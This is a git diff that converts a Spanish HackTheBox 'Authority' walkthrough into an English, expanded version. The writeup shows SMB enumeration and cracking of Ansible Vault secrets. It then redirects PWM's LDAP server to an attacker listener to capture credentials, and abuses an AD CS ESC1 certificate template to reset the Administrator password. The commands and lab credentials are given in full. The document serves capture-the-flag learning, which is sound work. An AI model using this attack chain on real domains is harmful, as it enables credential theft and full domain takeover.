@@ -1,21 +1,27 @@
 ---
-hidden: true
+description: >-
+  HackTheBox Authority Medium Windows writeup covering SMB enumeration, Ansible
+  Vault recovery, PWM LDAP credential disclosure, WinRM access, and AD CS ESC1
+  certificate abuse.
 icon: microsoft
 ---
 
-# Authority
+# Authority HackTheBox Writeup: Ansible Vault, PWM and AD CS ESC1
 
 {% embed url="https://app.hackthebox.com/machines/Authority" %}
 
 {% hint style="warning" %}
-**Skills**
+**Skills:**
 
-*
+* Active Directory and SMB enumeration
+* Ansible Vault password recovery and secret decryption
+* PWM LDAP credential disclosure
+* Active Directory Certificate Services ESC1 abuse
 {% endhint %}
 
-## Reconnaissance&#x20;
+### Reconnaissance
 
-esapce de travail&#x20;
+Create a workspace and confirm that the target is reachable:
 
 ```bash
 mkdir {nmap,content,script,exploit}
@@ -25,19 +31,19 @@ ping -c 1 10.129.229.56
 
 <figure><img src="../../.gitbook/assets/image (3386).png" alt=""><figcaption></figcaption></figure>
 
-scan nmap&#x20;
+Run a full TCP scan:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.129.229.56  -oG allPorts
 ```
 
-ports&#x20;
+The scan identifies the following open ports:
 
 > 53,80,88,135,139,389,445,464,593,636,3268,3269,5985,8443,9389,47001,49664,49665,49666,49667,49671,49680,49681,49684,49687,49690,49698,59138,59146
 
 <figure><img src="../../.gitbook/assets/image (3387).png" alt=""><figcaption></figcaption></figure>
 
-scan version&#x20;
+Enumerate service versions:
 
 ```bash
 nmap -sCV -p53,80,88,135,139,389,445,464,593,636,3268,3269,5985,8443,9389,47001,49664,49665,49666,49667,49671,49680,49681,49684,49687,49690,49698,59138,59146 10.129.229.56 -oN targeted
@@ -47,36 +53,38 @@ nmap -sCV -p53,80,88,135,139,389,445,464,593,636,3268,3269,5985,8443,9389,47001,
 
 <figure><img src="../../.gitbook/assets/image (3375).png" alt=""><figcaption></figcaption></figure>
 
-ponemos esto en el etc hosts
+Add the discovered domain names to `/etc/hosts`:
 
 ```bash
 echo '10.129.229.56 authority.htb.corp htb.corp ' >> /etc/hosts
 ```
 
-vamos con smbmap enumerar con el usuairop guest
+### SMB discovery and Ansible Vault recovery
+
+Enumerate SMB as the `guest` user:
 
 ```bash
 smbmap -H "10.129.229.56" -u 'guest' -p ''
 ```
 
-y vemos que hay la caprte development en read only
+The `Development` share is readable.
 
 <figure><img src="../../.gitbook/assets/image (3376).png" alt=""><figcaption></figcaption></figure>
 
-nos conectamos&#x20;
+Connect to the share:
 
 ```bash
 smbclient --user 'guest' "//10.129.229.56/Development"
 ```
 
-y hay estas 4 careptas
+The share contains four directories:
 
 ADCS\
 LDAP\
 PWM\
 SHARE
 
-nos lo llevmaos todo&#x20;
+Download the available files:
 
 ```bash
 recurse ON
@@ -86,13 +94,13 @@ mget *
 
 <figure><img src="../../.gitbook/assets/image (3378).png" alt=""><figcaption></figcaption></figure>
 
-de estos arcgivos podemos conseguir varia informaicon intersante
+Search the downloaded files for passwords:
 
 ```bash
 grep -rIn -- 'pass' .
 ```
 
-ADCS
+The ADCS configuration contains passphrases:
 
 ```bash
 ./main.yml:12:ca_passphrase: SuP3rS3creT
@@ -101,7 +109,7 @@ ADCS
 
 <figure><img src="../../.gitbook/assets/image (3379).png" alt=""><figcaption></figcaption></figure>
 
-y en PWM vemos crededenciales de tomcat&#x20;
+The PWM files also contain Tomcat credentials:
 
 ```bash
 ./ansible_inventory:2:ansible_password: Welcome1
@@ -111,7 +119,7 @@ y en PWM vemos crededenciales de tomcat&#x20;
 
 <figure><img src="../../.gitbook/assets/image (3380).png" alt=""><figcaption></figcaption></figure>
 
-en PWM encontramos en default un main.yml con este conetenido&#x20;
+The PWM default configuration includes three Ansible Vault values:
 
 ```bash
 pwm_run_dir: "{{ lookup('env', 'PWD') }}"
@@ -150,7 +158,7 @@ ldap_admin_password: !vault |
           3764
 ```
 
-vamos a poner paracada hash en un fichero hash y con ansible2john.py lo convertimso
+Save each vault value to a separate file. Convert them to John the Ripper format:
 
 ```bash
 ansible2john.py hash1.txt > hash1
@@ -162,7 +170,7 @@ ansible2john.py hash3.txt > hash3
 
 <figure><img src="../../.gitbook/assets/image (3382).png" alt=""><figcaption></figcaption></figure>
 
-y lo crackeamos con el rockyou
+Crack the hashes with the RockYou wordlist:
 
 ```bash
 john --wordlist=`fzf-wordlists` hash1
@@ -170,49 +178,49 @@ john --wordlist=`fzf-wordlists` hash2
 john --wordlist=`fzf-wordlists` hash3
 ```
 
-este es el oasswird oara  todos
+All three vault values use the same password:
 
-* !@#$%^&\*
+* `!@#$%^&*`
 
 <figure><img src="../../.gitbook/assets/image (3383).png" alt=""><figcaption></figcaption></figure>
 
-entonces usaremos asnible vault para dectypt uno por uno&#x20;
+Decrypt each Ansible Vault value:
 
 ```bash
 cat hash1.txt | ansible-vault decrypt
 ```
 
-* svc\_pwm
+* `svc_pwm`
 
 ```bash
 cat hash2.txt | ansible-vault decrypt
 ```
 
-* pWm\_@dm!N\_!23
+* `pWm_@dm!N_!23`
 
 ```bash
 cat hash3.txt | ansible-vault decrypt
 ```
 
-* DevT3st@123
+* `DevT3st@123`
 
-nos conectamos en le puerto 8443 con esta contraseña DevT3st@123 en config manager&#x20;
+### PWM LDAP credential disclosure
+
+Use `DevT3st@123` to access the PWM Configuration Manager on port `8443`.
 
 <figure><img src="../../.gitbook/assets/image (3385).png" alt=""><figcaption></figcaption></figure>
 
-y despeus al config editor con la pWm\_@dm!N\_!23
+Then access the Configuration Editor with `pWm_@dm!N_!23`.
 
 <figure><img src="../../.gitbook/assets/image (3388).png" alt=""><figcaption></figcaption></figure>
 
-vamos a añadir un nuevo servidor ldap&#x20;
-
-nso ponemos en escuaha puerto 389
+Add a new LDAP server that points to the attacker-controlled host. Start a listener on port `389`:
 
 ```bash
 nc -nvlp 389
 ```
 
-añadimos nuestro servidor&#x20;
+Use the following LDAP endpoint in the PWM configuration:
 
 ```bash
 ldap://10.10.14.40:389
@@ -220,7 +228,7 @@ ldap://10.10.14.40:389
 
 <figure><img src="../../.gitbook/assets/image (3389).png" alt=""><figcaption></figcaption></figure>
 
-y nos llega esto las creds
+PWM sends the LDAP bind credentials to the listener:
 
 {% code overflow="wrap" %}
 ```bash
@@ -230,12 +238,12 @@ y nos llega esto las creds
 
 <figure><img src="../../.gitbook/assets/image (3391).png" alt=""><figcaption></figcaption></figure>
 
-tenemos estas creds
+The recovered credentials are:
 
-* svc\_ldap
-* lDaP\_1n\_th3\_cle4r!
+* Username: `svc_ldap`
+* Password: `lDaP_1n_th3_cle4r!`
 
-verficamos y funcona
+Validate the credentials and enumerate SMB shares:
 
 {% code overflow="wrap" %}
 ```bash
@@ -244,15 +252,27 @@ nxc smb 10.129.229.56 -u 'svc_ldap' -p 'lDaP_1n_th3_cle4r!' --shares
 ```
 {% endcode %}
 
-y tenemos acceso al la carpeta departemen tshares&#x20;
+The account can access the `Department Shares` directory.
 
 <figure><img src="../../.gitbook/assets/image (3392).png" alt=""><figcaption></figcaption></figure>
 
-pero no hay nada dentro&#x20;
+The directory contains no useful files.
 
 <figure><img src="../../.gitbook/assets/image (3393).png" alt=""><figcaption></figcaption></figure>
 
-vamos con nxc los certifcador y vemos que hay uno&#x20;
+The same account has WinRM access. Connect and retrieve the user flag:
+
+{% code overflow="wrap" %}
+```bash
+evil-winrm -i 10.129.229.56 -u 'svc_ldap' -p 'lDaP_1n_th3_cle4r!'    
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image.png" alt=""><figcaption></figcaption></figure>
+
+### AD CS ESC1 privilege escalation
+
+Enumerate Active Directory Certificate Services:
 
 {% code overflow="wrap" %}
 ```bash
@@ -262,7 +282,7 @@ nxc ldap 10.129.229.56 -u 'svc_ldap' -p 'lDaP_1n_th3_cle4r!' -M adcs
 
 <figure><img src="../../.gitbook/assets/image (3394).png" alt=""><figcaption></figcaption></figure>
 
-vamos a ver si es vuln y nos dice que es uvln a ESC1 con este ca AUTHORITY-CA y estew template name CorpVPN
+Check for vulnerable certificate templates:
 
 {% code overflow="wrap" %}
 ```bash
@@ -270,12 +290,104 @@ certipy find -u 'svc_ldap' -p 'lDaP_1n_th3_cle4r!' -dc-ip 10.129.229.56 -vulnera
 ```
 {% endcode %}
 
+The `CorpVPN` template is vulnerable to ESC1. The certification authority is `AUTHORITY-CA`.
+
 <figure><img src="../../.gitbook/assets/image (3395).png" alt=""><figcaption></figcaption></figure>
 
-vamos ea exeuctare&#x20;
+Request a certificate for `Administrator`:
 
 {% code overflow="wrap" %}
 ```bash
-certipy req -u svc_ldap@authority.htb -p 'lDaP_1n_th3_cle4r!' -dc-ip 10.129.229.56 -ca AUTHORITY-CA -template CorpVPN -upn administratorce
+certipy req -u svc_ldap@authority.htb -p 'lDaP_1n_th3_cle4r!' -dc-ip 10.129.229.56 -ca AUTHORITY-CA -template CorpVPN -upn administrator
 ```
 {% endcode %}
+
+The request fails with `CERTSRV_E_TEMPLATE_DENIED`.
+
+<figure><img src="../../.gitbook/assets/image (1).png" alt=""><figcaption></figcaption></figure>
+
+`svc_ldap` can create up to ten computer accounts. Confirm the machine-account quota, then create a computer account:
+
+{% code overflow="wrap" %}
+```bash
+nxc ldap 10.129.229.56 -u 'svc_ldap' -p 'lDaP_1n_th3_cle4r!' -M maq
+
+addcomputer.py -computer-name 'jordan' -computer-pass 'Password1234!' -dc-host authority.htb -domain-netbios "authority.htb" "authority.htb"/"svc_ldap":'lDaP_1n_th3_cle4r!'
+
+# Or:
+
+bloodyad --host authority.htb -d authority.htb -u svc_ldap -p 'lDaP_1n_th3_cle4r!' add computer jordan Password1234!
+```
+{% endcode %}
+
+This creates the `jordan$` machine account.
+
+<figure><img src="../../.gitbook/assets/image (2).png" alt=""><figcaption></figcaption></figure>
+
+Request an Administrator certificate through the vulnerable template:
+
+{% code overflow="wrap" %}
+```bash
+certipy req -u jordan$ -p 'Password1234!' -target-ip 10.129.229.56 -dc-ip 10.129.229.56 -ca AUTHORITY-CA -template CorpVPN -upn administrator@authority.htb -sid S-1-5-21-622327497-3269355298-2248959698-500
+```
+{% endcode %}
+
+The request creates `administrator.pfx`.
+
+<figure><img src="../../.gitbook/assets/image (3).png" alt=""><figcaption></figcaption></figure>
+
+Kerberos authentication fails with `KDC_ERR_PADATA_TYPE_NOSUPP`. Extract the certificate and private key for Pass-the-Certificate:
+
+{% code overflow="wrap" %}
+```bash
+certipy cert -pfx administrator.pfx -nokey -out user.crt 
+
+certipy cert -pfx administrator.pfx -nocert -out user.key
+```
+{% endcode %}
+
+Grant the `Administrator` account the rights required for certificate-based modification:
+
+{% code overflow="wrap" %}
+```bash
+passthecert.py -action modify_user -crt "user.crt" -key "user.key" -domain "authority.htb" -dc-ip "10.129.229.56" -target "administrator" -elevate
+```
+{% endcode %}
+
+Open an LDAP shell with the certificate:
+
+{% code overflow="wrap" %}
+```bash
+passthecert.py -action ldap-shell -crt user.crt -key user.key -domain "authority.htb" -dc-ip "10.129.229.56" 
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (3396).png" alt=""><figcaption></figcaption></figure>
+
+Authenticate to LDAP with the Administrator certificate:
+
+{% code overflow="wrap" %}
+```bash
+certipy auth -pfx administrator.pfx -dc-ip "10.129.229.56" -ldap-shell
+```
+{% endcode %}
+
+Reset the `Administrator` password:
+
+{% code overflow="wrap" %}
+```bash
+change_password Administrator Password1234!
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (3397).png" alt=""><figcaption></figcaption></figure>
+
+Connect as `Administrator` and retrieve the root flag:
+
+{% code overflow="wrap" %}
+```bash
+evil-winrm -i 10.129.229.56 -u 'Administrator' -p Password1234!
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (3398).png" alt=""><figcaption></figcaption></figure>
